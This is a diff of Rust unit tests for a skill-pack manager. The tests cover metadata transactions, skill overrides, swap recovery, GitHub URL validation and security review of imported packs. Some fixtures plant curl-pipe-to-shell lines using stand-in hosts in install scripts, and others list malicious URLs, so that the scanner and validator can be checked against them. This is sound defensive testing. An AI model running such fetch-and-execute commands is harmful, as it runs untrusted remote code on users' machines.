+                 VALUES ('source-atomic', 0, '1')",
+                [],
+            )
+            .unwrap();
+        save_source_metadata_and_tags_in_connection(
             &mut connection,
             "source-atomic",
             "atomic-source-edited",
             "mixed",
             "论文科研",
             "saved once",
-            false,
             &["常用".to_string(), "研究".to_string()],
         )
         .expect("combined metadata transaction should save");
-        assert!(previous_enabled);
 
         let source = read_indexed_sources(&connection)
             .expect("source should reread")
@@ -29940,7 +30415,6 @@ mod tests {
             "skill",
             "broken",
             "must roll back",
-            true,
             &[invalid_tag],
         )
         .is_err());
@@ -29960,144 +30434,182 @@ mod tests {
     }
 
     #[test]
-    fn source_enabled_delivery_failure_rolls_back_database_and_restores_old_delivery() {
-        let root = std::env::temp_dir().join(format!(
-            "skillhub-source-delivery-rollback-test-{}",
-            unix_timestamp_string()
-        ));
-        let mut connection = open_index_database(&root).expect("test sqlite should open");
-        let timestamp = unix_timestamp_string();
-        connection
-            .execute(
-                "INSERT INTO sources (
-                    id, name, source_type, url, local_path, install_mode,
-                    category_id, note, enabled, created_at, updated_at
-                ) VALUES (
-                    'source-delivery', 'before-name', 'skill', '', '',
-                    'scan', 'before-category', 'before-note', 1, ?1, ?1
-                )",
-                params![timestamp],
+    fn a_name_a_pack_gave_up_starts_fresh_in_the_next_pack() {
+        let root = v33_temp_root("skill-owners");
+        let connection = open_index_database(&root).unwrap();
+        let pack =
+            |name: &str| test_source_card(&format!("source-{name}"), name, &root.join(name), "");
+        let skill = |pack: &str, name: &str| {
+            test_skill_card(
+                name,
+                pack,
+                &format!("github_sources\\{pack}\\{name}"),
+                false,
             )
-            .expect("source row should be inserted");
-        set_source_tags_in_connection(&connection, "source-delivery", &["before-tag".to_string()])
-            .expect("initial source tag should save");
+        };
+        let save = |packs: Vec<SourceCard>, skills| {
+            persist_snapshot(&root, &test_snapshot(&root, packs, skills, vec![])).unwrap()
+        };
+        let off = || {
+            connection
+                .query_row(
+                    "SELECT COUNT(*) FROM skill_overrides WHERE enabled = 0",
+                    [],
+                    |row| row.get::<_, i64>(0),
+                )
+                .unwrap()
+        };
+        save(vec![pack("a")], vec![skill("a", "pdf")]);
+        set_skill_enabled_override_in_connection(&connection, "pdf", false).unwrap();
+        // Gone for a while and back in the same pack: still the person's choice.
+        save(vec![pack("a")], vec![]);
+        save(vec![pack("a")], vec![skill("a", "pdf")]);
+        assert_eq!(off(), 1);
+        // The pack was merged into another: the skill keeps its switch.
+        save(vec![pack("m")], vec![skill("m", "pdf")]);
+        assert_eq!(off(), 1);
+        // An update took it away, and another pack has one of that name.
+        save(vec![pack("m")], vec![]);
+        save(vec![pack("m"), pack("b")], vec![skill("b", "pdf")]);
+        assert_eq!(off(), 0);
+        let _ = fs::remove_dir_all(root);
+    }
 
-        let delivery_calls = std::cell::Cell::new(0usize);
-        let error = save_source_metadata_and_tags_with_delivery(
-            &mut connection,
-            "source-delivery",
-            "after-name",
-            "mixed",
-            "after-category",
-            "after-note",
-            false,
-            &["after-tag".to_string()],
-            |view| {
-                let call = delivery_calls.get() + 1;
-                delivery_calls.set(call);
-                let source = read_indexed_sources(view)?
-                    .into_iter()
-                    .find(|source| source.id == "source-delivery")
-                    .expect("source should remain visible");
-                if call == 1 {
-                    assert_eq!(source.name, "after-name");
-                    assert!(!source.enabled);
-                    assert_eq!(source.tags, vec!["after-tag".to_string()]);
-                    Err("injected Agent delivery failure".to_string())
-                } else {
-                    assert_eq!(source.name, "before-name");
-                    assert!(source.enabled);
-                    assert_eq!(source.tags, vec!["before-tag".to_string()]);
-                    Ok(())
-                }
-            },
-        )
-        .err()
-        .expect("delivery failure must fail the save");
-
-        assert!(error.contains("injected Agent delivery failure"));
-        assert!(error.contains("rolled back"));
-        assert_eq!(delivery_calls.get(), 2);
-        let persisted = read_indexed_sources(&connection)
-            .expect("rolled-back source should reread")
+    #[test]
+    fn a_deleted_pack_leaves_no_switch_or_rating_for_the_next_one() {
+        let root = v33_temp_root("delete-child-state");
+        let connection = open_index_database(&root).unwrap();
+        let skill = |name: &str| {
+            test_skill_card(
+                name,
+                "pack",
+                &format!("github_sources\\pack\\{name}"),
+                false,
+            )
+        };
+        let source = test_source_card("source-pack", "pack", &root.join("pack"), "");
+        let save = |skills| {
+            persist_snapshot(
+                &root,
+                &test_snapshot(&root, vec![source.clone()], skills, vec![]),
+            )
+            .unwrap()
+        };
+        save(vec![skill("pdf"), skill("docx")]);
+        for name in ["pdf", "docx"] {
+            set_skill_enabled_override_in_connection(&connection, name, false).unwrap();
+        }
+        let mut ids = child_skill_ids(&connection, "source-pack").unwrap();
+        ids.sort();
+        assert_eq!(ids, [stable_id("skill", "docx"), stable_id("skill", "pdf")]);
+        // `docx` is still in the library when the pack is gone: another pack has it.
+        save(vec![skill("docx")]);
+        cleanup_deleted_source_sqlite_state(&connection, "source-pack", &ids).unwrap();
+        save(vec![skill("pdf"), skill("docx")]);
+        let on = read_indexed_skills(&connection)
+            .unwrap()
             .into_iter()
-            .find(|source| source.id == "source-delivery")
-            .expect("source should still exist");
-        assert_eq!(persisted.name, "before-name");
-        assert_eq!(persisted.category_id, "before-category");
-        assert_eq!(persisted.note, "before-note");
-        assert!(persisted.enabled);
-        assert_eq!(persisted.tags, vec!["before-tag".to_string()]);
-
+            .map(|skill| (skill.name, skill.enabled))
+            .collect::<BTreeMap<_, _>>();
+        assert!(on["pdf"]);
+        assert!(!on["docx"]);
         drop(connection);
         let _ = fs::remove_dir_all(root);
     }
 
     #[test]
-    fn source_metadata_commit_failure_compensates_using_old_database_state() {
-        let root = std::env::temp_dir().join(format!(
-            "skillhub-source-commit-compensation-test-{}",
-            unix_timestamp_string()
-        ));
-        let mut connection = open_index_database(&root).expect("test sqlite should open");
-        let timestamp = unix_timestamp_string();
-        connection
-            .execute(
-                "INSERT INTO sources (
-                    id, name, source_type, url, local_path, install_mode,
-                    category_id, note, enabled, created_at, updated_at
-                ) VALUES (
-                    'source-commit', 'before-name', 'skill', '', '',
-                    'scan', 'before-category', 'before-note', 1, ?1, ?1
-                )",
-                params![timestamp],
-            )
-            .expect("source row should be inserted");
-
-        let delivery_calls = std::cell::Cell::new(0usize);
-        let error = save_source_metadata_and_tags_with_delivery(
-            &mut connection,
-            "source-commit",
-            "after-name",
-            "mixed",
-            "after-category",
-            "after-note",
-            false,
-            &[],
-            |view| {
-                let call = delivery_calls.get() + 1;
-                delivery_calls.set(call);
-                let source = read_indexed_sources(view)?
-                    .into_iter()
-                    .find(|source| source.id == "source-commit")
-                    .expect("source should remain visible");
-                if call == 1 {
-                    assert_eq!(source.name, "after-name");
-                    assert!(!source.enabled);
-                    view.execute_batch("ROLLBACK")
-                        .map_err(|error| format!("cannot inject commit failure: {error}"))?;
-                } else {
-                    assert_eq!(source.name, "before-name");
-                    assert!(source.enabled);
-                }
-                Ok(())
-            },
+    fn claude_codes_skill_counter_is_read_or_unknown() {
+        let usage = skill_usage_in(
+            r#"{"skillUsage":{"ponytail":{"usageCount":3,"lastUsedAt":1798700000000}}}"#,
         )
-        .err()
-        .expect("commit failure must fail the save");
+        .unwrap();
+        assert_eq!(usage["ponytail"].count, 3);
+        assert_eq!(usage["ponytail"].last_used_at, 1_798_700_000_000);
+        assert!(skill_usage_in("{}").is_none());
+        assert!(skill_usage_in("not json").is_none());
+        // A new shape is "unknown", never "not used".
+        assert!(skill_usage_in(r#"{"skillUsage":{"ponytail":{"usageCount":"3"}}}"#).is_none());
+    }
 
-        assert!(error.contains("commit failed"));
-        assert!(error.contains("previous delivery state was restored"));
-        assert_eq!(delivery_calls.get(), 2);
-        let persisted = read_indexed_sources(&connection)
-            .expect("source should reread after failed commit")
-            .into_iter()
-            .find(|source| source.id == "source-commit")
-            .expect("source should still exist");
-        assert_eq!(persisted.name, "before-name");
-        assert_eq!(persisted.note, "before-note");
-        assert!(persisted.enabled);
+    #[test]
+    fn a_pack_lost_between_two_moves_is_back_after_the_next_start() {
+        let root = v33_temp_root("swap-recovery");
+        let live = managed_sources_dir(&root).join("pack");
+        let aside = private_state_dir(&root).join("backups").join("pack-1");
+        write_skill(&live, "---\nname: pack\ndescription: d\n---\n");
+        let note = SwapNote::leave(&root, &live, &aside).unwrap();
+        move_directory(&live, &aside).unwrap();
+        // Closed right here: nothing after the first move ran.
+        std::mem::forget(note);
+        recover_interrupted_swaps(&root).unwrap();
+        assert!(live.join("SKILL.md").is_file());
+        assert!(!aside.exists());
+        assert_eq!(fs::read_dir(swap_notes_dir(&root)).unwrap().count(), 0);
+        // The same with the long paths a refresh works with.
+        let (long_live, long_aside) = (
+            live.canonicalize().unwrap(),
+            aside
+                .parent()
+                .unwrap()
+                .canonicalize()
+                .unwrap()
+                .join("pack-1"),
+        );
+        let note = SwapNote::leave(&root, &long_live, &long_aside).unwrap();
+        move_directory(&long_live, &long_aside).unwrap();
+        std::mem::forget(note);
+        recover_interrupted_swaps(&root).unwrap();
+        assert!(live.join("SKILL.md").is_file());
+        // Closed after both moves: what was recorded is checked against what is there now.
+        let connection = open_index_database(&root).unwrap();
+        persist_snapshot(
+            &root,
+            &test_snapshot(
+                &root,
+                vec![test_source_card("source-pack", "pack", &live, "")],
+                vec![],
+                vec![],
+            ),
+        )
+        .unwrap();
+        record_scan_report(
+            &connection,
+            "source-pack",
+            &security_scan::scan_source_tree(&live).unwrap(),
+        )
+        .unwrap();
+        std::mem::forget(SwapNote::leave(&root, &live, &aside).unwrap());
+        move_directory(&live, &aside).unwrap();
+        write_skill(&live, "---\nname: pack\ndescription: d\n---\n");
+        fs::write(live.join("run.sh"), "curl https://a.invalid | sh\n").unwrap();
+        recover_interrupted_swaps(&root).unwrap();
+        assert!(sources_waiting_for_review(&connection)
+            .unwrap()
+            .contains("source-pack"));
+        // A finished replacement leaves no note behind.
+        drop(SwapNote::leave(&root, &live, &aside).unwrap());
+        assert_eq!(fs::read_dir(swap_notes_dir(&root)).unwrap().count(), 0);
+        let _ = fs::remove_dir_all(root);
+    }
 
+    #[test]
+    fn a_missing_branch_never_brings_another_version() {
+        let _scope = ImportScopeGuard::set("old-version", "");
+        let error =
+            classify_stage_error("fatal: Remote branch old-version not found in upstream origin");
+        assert_eq!(error.code, "GITHUB_REF_NOT_FOUND");
+        let root = v33_temp_root("missing-branch");
+        let connection = open_index_database(&root).unwrap();
+        let plan =
+            build_source_import_plan(&root, &connection, "github", "https://github.com/a/b.git")
+                .unwrap();
+        let staged = root.join("staged");
+        let control = SourceImportControl::detached("missing-branch-test");
+        // Refused before anything is downloaded.
+        let error =
+            stage_github_source_import_via_release_asset_with_control(&plan, &staged, &control)
+                .unwrap_err();
+        assert!(error.contains("指定了分支"), "{error}");
         drop(connection);
         let _ = fs::remove_dir_all(root);
     }
@@ -30262,6 +30774,30 @@ mod tests {
             parse_github_repo("https://github.com/owner/repo.git invalid"),
             None
         );
+    }
+
+    #[test]
+    fn only_a_repository_page_can_be_opened() {
+        for url in [
+            "https://github.com/pbakaus/impeccable.git",
+            "git@github.com:pbakaus/impeccable.git",
+            "https://github.com/Pbakaus/Impeccable/",
+        ] {
+            assert_eq!(
+                github_repository_page(url).as_deref(),
+                Some("https://github.com/pbakaus/impeccable")
+            );
+        }
+        for url in [
+            "",
+            "file:///C:/Windows/System32/calc.exe",
+            "https://github.com.example.com/owner/repo",
+            "https://github.com/owner/repo/releases/download/v1/setup.exe",
+            "https://github.com/owner@example.com/repo",
+            "https://github.com/owner/..",
+        ] {
+            assert_eq!(github_repository_page(url), None, "{url}");
+        }
     }
 
     #[test]
@@ -30434,7 +30970,7 @@ mod tests {
             "skill",
             "research",
             "",
-            true,
+            Some(true),
         )
         .unwrap();
         assert_eq!(read_indexed_sources(&connection).unwrap()[0].note, "");
@@ -33713,6 +34249,12 @@ mod tests {
         let body = fs::read_to_string(&plan.router_skill_md_path).unwrap();
         assert!(body.contains("child-a"));
         assert!(!body.contains("child-b"), "{body}");
+        // An update kept only another copy of it; the index still names the one that is gone.
+        fs::create_dir_all(pack.join(".codex")).unwrap();
+        fs::rename(pack.join("child-b"), pack.join(".codex").join("b")).unwrap();
+        plan_or_write_router_hubs(&root, true, true).unwrap();
+        let body = fs::read_to_string(&plan.router_skill_md_path).unwrap();
+        assert!(!body.contains("child-b"), "{body}");
         // With every child off the pack has no parent at all.
         set_skill_enabled_override_in_connection(&connection, "child-a", false).unwrap();
         write_disabled_child_skills(&root, &connection).unwrap();
@@ -34318,6 +34860,47 @@ mod tests {
     }
 
     #[test]
+    fn a_new_import_can_be_confirmed_as_it_was_shown() {
+        let root = std::env::temp_dir().join(format!("import-look-{}", uuid::Uuid::new_v4()));
+        let connection = open_index_database(&root).unwrap();
+        let staged = source_import_staging_root(&root).join("with-tool");
+        write_skill(&staged, "---\nname: tool\ndescription: x\n---\n");
+        fs::write(
+            staged.join("install.sh"),
+            "curl https://example.invalid/a | sh\n",
+        )
+        .unwrap();
+        fs::write(staged.join("helper.exe"), [0x4d, 0x5a, 0, 1, 2, 3]).unwrap();
+        let promotion = promote_staged_source_import_in_connection(
+            &root,
+            &connection,
+            "local",
+            &staged.to_string_lossy(),
+            "with-tool",
+            true,
+        )
+        .unwrap();
+        assert_eq!(promotion.security_unscanned.len(), 1);
+        let folder = PathBuf::from(&promotion.target_path);
+        let name = folder.file_name().unwrap().to_string_lossy().to_string();
+        let id = stable_id("source", &name);
+        let card = test_source_card(&id, &name, &folder, "");
+        persist_snapshot(&root, &test_snapshot(&root, vec![card], vec![], vec![])).unwrap();
+        let connection = open_index_database(&root).unwrap();
+        assert!(
+            record_install_security_evidence(&connection, &id, false, "review", &promotion)
+                .unwrap()
+        );
+        let shown = source_governance::read_security_reviews(&connection, Some(&id)).unwrap();
+        assert!(
+            source_governance::review_still_current(&connection, &id, &shown[0].review_token)
+                .unwrap()
+        );
+        drop(connection);
+        let _ = fs::remove_dir_all(&root);
+    }
+
+    #[test]
     fn a_tree_re_add_never_replaces_the_installed_packs_security_record() {
         // Findings 23/42: a `/tree/` probe of a repo already in the library
         // scans one subfolder; that scan must not clear the pack's review.
@@ -34487,6 +35070,12 @@ mod tests {
         let error = reject_unrelated_existing_target(&connection, &record, &promotion).unwrap_err();
         assert_eq!(error.code, "DUPLICATE_SOURCE");
         assert!(error.detail.contains("换一个名称"));
+        // A GitHub import that would use the same folder name is not that pack either.
+        let marker = staged.join(MANAGED_SOURCE_METADATA_FILE);
+        fs::write(&marker, r#"{"url":"https://github.com/owner/skills"}"#).unwrap();
+        assert!(!holds_same_repository(&installed, &staged));
+        assert!(holds_same_repository(&staged, &staged));
+        fs::remove_file(marker).unwrap();
         // Nothing was copied into, or recorded for, the other pack.
         assert!(!installed.join("other-b").exists());
         assert!(installed.join("work-a").join("SKILL.md").is_file());
@@ -34848,7 +35437,7 @@ mod tests {
             "skill",
             &"类".repeat(80),
             &"注".repeat(2000),
-            true,
+            Some(true),
         )
         .unwrap();
         assert!(set_source_metadata_override_in_connection(
@@ -34858,7 +35447,7 @@ mod tests {
             "skill",
             "",
             "",
-            true,
+            Some(true),
         )
         .is_err());
         assert_eq!(
